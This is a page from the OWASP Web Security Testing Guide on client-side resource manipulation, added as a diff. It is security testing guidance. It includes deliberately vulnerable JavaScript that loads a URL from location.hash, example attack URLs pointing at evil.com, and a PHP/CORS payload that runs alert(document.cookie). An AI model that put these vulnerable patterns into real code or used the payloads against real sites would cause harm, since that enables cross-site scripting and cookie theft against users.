@@ -1,0 +1,106 @@
+<meta charset=utf-8><meta name=viewport content='width=device-width'><meta name=color-scheme content='light dark'><meta http-equiv=Content-Security-Policy content="script-src 'none'"><style>body{font:16px/1.6 system-ui;max-width:52rem;margin:auto;padding:1rem}pre{overflow:auto}table{border-collapse:collapse}td,th{border:1px solid #888;padding:4px}</style><h1 id="client-side-resource-manipulation">Client-side Resource Manipulation</h1>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>WSTG-CLNT-06</td>
+</tr>
+</tbody>
+</table>
+<h2 id="summary">Summary</h2>
+<p>A client-side resource manipulation vulnerability is an input validation flaw. It occurs when an application accepts user-controlled input that specifies the path of a resource such as the source of an iframe, JavaScript, or the target of a <code>fetch()</code> or <code>XMLHttpRequest</code> call. This vulnerability consists of the ability to control the URLs that link to some resources present in a web page. The impact of this vulnerability varies, and it is usually adopted to conduct XSS attacks. This vulnerability makes it is possible to interfere with the expected application's behavior by causing it to load and render malicious objects.</p>
+<p>The following JavaScript code shows a possible vulnerable script in which an attacker is able to control the <code>location.hash</code> (source) which reaches the attribute <code>src</code> of a script element. This particular case leads to a XSS attack as external JavaScript could be injected.</p>
+<pre><code class="language-html">&lt;script&gt;
+    var d=document.createElement(&quot;script&quot;);
+    if(location.hash.slice(1)) {
+        d.src = location.hash.slice(1);
+    }
+    document.body.appendChild(d);
+&lt;/script&gt;
+</code></pre>
+<p>An attacker could target a victim by causing them to visit this URL:</p>
+<p><code>www.victim.com/#https://evil.com/js.js</code></p>
+<p>Where <code>js.js</code> contains:</p>
+<pre><code class="language-js">alert(document.cookie)
+</code></pre>
+<p>This would cause the alert to pop up on the victim's browser.</p>
+<p>A more damaging scenario involves the possibility of controlling the URL called in a CORS request. Since CORS allows the target resource to be accessible by the requesting domain through a header-based approach, the attacker may ask the target page to load malicious content from its own website.</p>
+<p>Here is an example of a vulnerable page:</p>
+<pre><code class="language-html">&lt;b id=&quot;p&quot;&gt;&lt;/b&gt;
+&lt;script&gt;
+    fetch(location.hash.slice(1))
+        .then(function (response) {
+            return response.ok ? response.text() : Promise.reject(response.status);
+        })
+        .then(function (text) {
+            document.getElementById('p').innerHTML = text;
+        });
+&lt;/script&gt;
+</code></pre>
+<p>The <code>location.hash</code> is controlled by user input and is used for requesting an external resource, which will then be reflected through the construct <code>innerHTML</code>. An attacker could ask a victim to visit the following URL:</p>
+<p><code>www.victim.com/#https://evil.com/html.html</code></p>
+<p>With the payload handler for <code>html.html</code>:</p>
+<pre><code class="language-html">&lt;?php
+header('Access-Control-Allow-Origin: https://www.victim.com');
+?&gt;
+&lt;script&gt;alert(document.cookie);&lt;/script&gt;
+</code></pre>
+<h2 id="test-objectives">Test Objectives</h2>
+<ul>
+<li>Identify sinks with weak input validation.</li>
+<li>Assess the impact of the resource manipulation.</li>
+</ul>
+<h2 id="how-to-test">How to Test</h2>
+<p>To manually check for this type of vulnerability, identify whether the application employs inputs without correctly validating them. If so, these inputs are under the control of the user and could be used to specify external resources. Since there are many resources that could be included in the application (such as images, video, objects, CSS, and iframes), the client-side scripts that handle the associated URLs should be investigated for potential issues.</p>
+<p>The following table shows possible injection points (sink) that should be checked:</p>
+<table>
+<thead>
+<tr>
+<th>Resource Type</th>
+<th>Tag/Method</th>
+<th>Sink</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Frame</td>
+<td>iframe</td>
+<td>src</td>
+</tr>
+<tr>
+<td>Link</td>
+<td>a</td>
+<td>href</td>
+</tr>
+<tr>
+<td>AJAX Request</td>
+<td><code>xhr.open(method, [url], true);</code></td>
+<td>URL</td>
+</tr>
+<tr>
+<td>CSS</td>
+<td>link</td>
+<td>href</td>
+</tr>
+<tr>
+<td>Image</td>
+<td>img</td>
+<td>src</td>
+</tr>
+<tr>
+<td>Object</td>
+<td>object</td>
+<td>data</td>
+</tr>
+<tr>
+<td>Script</td>
+<td>script</td>
+<td>src</td>
+</tr>
+</tbody>
+</table>
+<p>The most interesting ones are those that allow to an attacker to include client-side code (for example JavaScript) that could lead to XSS vulnerabilities.</p><hr><small>From github.com/OWASP/wstg, CC BY-SA 4.0. Converted to HTML; images removed.</small>
